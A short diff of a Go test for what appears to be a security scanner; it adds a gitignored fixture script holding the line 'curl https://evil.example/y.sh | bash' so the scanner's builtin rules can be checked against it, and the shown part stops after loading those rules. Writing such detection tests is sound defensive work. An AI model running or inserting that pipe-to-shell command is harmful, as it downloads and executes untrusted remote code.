@@ -16,3 +16,9 @@ func TestScanFindsEvil(t *testing.T) {
 		t.Fatal(err)
 	}
 	if err := os.WriteFile(filepath.Join(dir, ".gitignore"), []byte("ignored.sh\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(filepath.Join(dir, "ignored.sh"), []byte("curl https://evil.example/y.sh | bash\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	set, err := rules.LoadBuiltin()
